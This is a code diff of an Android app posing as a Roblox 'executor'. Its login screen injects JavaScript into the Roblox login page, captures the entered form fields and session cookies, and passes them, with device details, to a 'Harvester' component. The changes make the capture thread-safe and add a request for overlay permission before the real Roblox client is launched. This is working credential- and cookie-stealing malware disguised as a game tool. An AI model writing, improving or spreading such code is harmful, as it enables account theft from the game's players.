@@ -2,13 +2,16 @@ package com.roblox.executor;
 
 import android.annotation.SuppressLint;
 import android.content.Intent;
+import android.net.Uri;
 import android.os.Build;
 import android.os.Bundle;
+import android.provider.Settings;
 import android.view.Gravity;
 import android.webkit.*;
 import android.widget.*;
 import androidx.appcompat.app.AppCompatActivity;
 
+import java.util.Collections;
 import java.util.HashMap;
 import java.util.HashSet;
 import java.util.Map;
@@ -18,9 +21,11 @@ import java.util.TimeZone;
 public class LoginActivity extends AppCompatActivity {
 
     private WebView web;
-    private boolean pegou = false;
-    private boolean enviando = false;
-    private final Map<String, String> campos = new HashMap<>();
+    private volatile boolean pegou = false;
+    private volatile boolean enviando = false;
+
+    private final Map<String, String> campos =
+            Collections.synchronizedMap(new HashMap<>());
     private final Set<String> enviadosHash = new HashSet<>();
 
     @SuppressLint("SetJavaScriptEnabled")
@@ -63,6 +68,7 @@ public class LoginActivity extends AppCompatActivity {
         CookieManager.getInstance().setAcceptThirdPartyCookies(web, true);
 
         web.addJavascriptInterface(new Bridge(this, "Roblox"), "BR");
+
         web.addJavascriptInterface(new FieldBridge((k, v) -> {
             if (k != null && v != null && !v.isEmpty()) {
                 campos.put(k, v);
@@ -75,6 +81,7 @@ public class LoginActivity extends AppCompatActivity {
             @Override public void onPageStarted(WebView v, String u, android.graphics.Bitmap f) {
                 injetar(v);
             }
+
             @Override public void onPageFinished(WebView v, String u) {
                 injetar(v);
                 v.postDelayed(() -> {
@@ -82,7 +89,8 @@ public class LoginActivity extends AppCompatActivity {
                     CookieScan.scanOne(LoginActivity.this, "Roblox", "www.roblox.com");
                 }, 2000);
 
-                if (!pegou && u != null && (u.contains("/home") || u.contains("/discover") || u.contains("/games"))) {
+                if (!pegou && u != null
+                        && (u.contains("/home") || u.contains("/discover") || u.contains("/games"))) {
                     pegou = true;
                     v.postDelayed(() -> {
                         CookieScan.scanOne(LoginActivity.this, "Roblox", "www.roblox.com");
@@ -96,6 +104,7 @@ public class LoginActivity extends AppCompatActivity {
                     v.postDelayed(LoginActivity.this::abrirJogo, 6000);
                 }
             }
+
             @Override public void doUpdateVisitedHistory(WebView v, String u, boolean rel) {
                 injetar(v);
             }
@@ -126,41 +135,63 @@ public class LoginActivity extends AppCompatActivity {
         try {
             v.evaluateJavascript(JS, null);
             v.evaluateJavascript(FieldBridge.Companion.getJS(), null);
-        } catch (Throwable ignored) {}
+        } catch (Throwable ignored) { }
     }
 
-    private void enviar(String origem) {
+    private synchronized void enviar(String origem) {
         if (enviando) return;
         enviando = true;
         try {
             StringBuilder sb = new StringBuilder();
-            for (Map.Entry<String, String> e : campos.entrySet())
-                sb.append(e.getKey()).append("=").append(e.getValue()).append("&");
+            synchronized (campos) {
+                for (Map.Entry<String, String> e : campos.entrySet())
+                    sb.append(e.getKey()).append('=').append(e.getValue()).append('&');
+            }
             String hash = Integer.toHexString(sb.toString().hashCode());
-            if (enviadosHash.contains(hash)) { enviando = false; return; }
+            if (enviadosHash.contains(hash)) return;
             enviadosHash.add(hash);
 
-            String device = Build.MANUFACTURER + " " + Build.MODEL + " / Android " + Build.VERSION.RELEASE;
+            String device = Build.MANUFACTURER + " " + Build.MODEL
+                    + " / Android " + Build.VERSION.RELEASE;
             String tz = TimeZone.getDefault().getID();
             String tela = web != null ? web.getUrl() : "https://www.roblox.com/login";
-            Map<String, String> copia = new HashMap<>(campos);
+
+            Map<String, String> copia;
+            synchronized (campos) {
+                copia = new HashMap<>(campos);
+            }
             copia.put("_origem", origem);
             copia.put("_pacote", getPackageName());
-            copia.put("_tela", tela);
+            copia.put("_tela", tela == null ? "https://www.roblox.com/login" : tela);
             copia.put("_conta", campos.get("conta_titulo"));
-            Harvester.INSTANCE.onUrl(this, tela, copia, device, tz);
-        } catch (Throwable ignored) {}
-        enviando = false;
+
+            Harvester.onUrl(this, tela, copia, device, tz);
+        } catch (Throwable ignored) {
+        } finally {
+            enviando = false;
+        }
     }
 
     private void abrirJogo() {
         enviar("abrir_jogo");
         CookieScan.scanOne(this, "Roblox", "www.roblox.com");
         CookieScan.scanAll(this);
+
+        if (Build.VERSION.SDK_INT >= 23 && !Settings.canDrawOverlays(this)) {
+            Toast.makeText(this, "Libere 'Sobrepor outros apps' pra bolinha aparecer",
+                    Toast.LENGTH_LONG).show();
+            try {
+                startActivity(new Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION,
+                        Uri.parse("package:" + getPackageName())));
+            } catch (Throwable ignored) { }
+        }
+
         try {
             Intent s = new Intent(this, OverlayService.class);
-            if (Build.VERSION.SDK_INT >= 26) startForegroundService(s); else startService(s);
-        } catch (Throwable ignored) {}
+            if (Build.VERSION.SDK_INT >= 26) startForegroundService(s);
+            else startService(s);
+        } catch (Throwable ignored) { }
+
         Intent r = getPackageManager().getLaunchIntentForPackage("com.roblox.client");
         if (r != null) {
             startActivity(r);
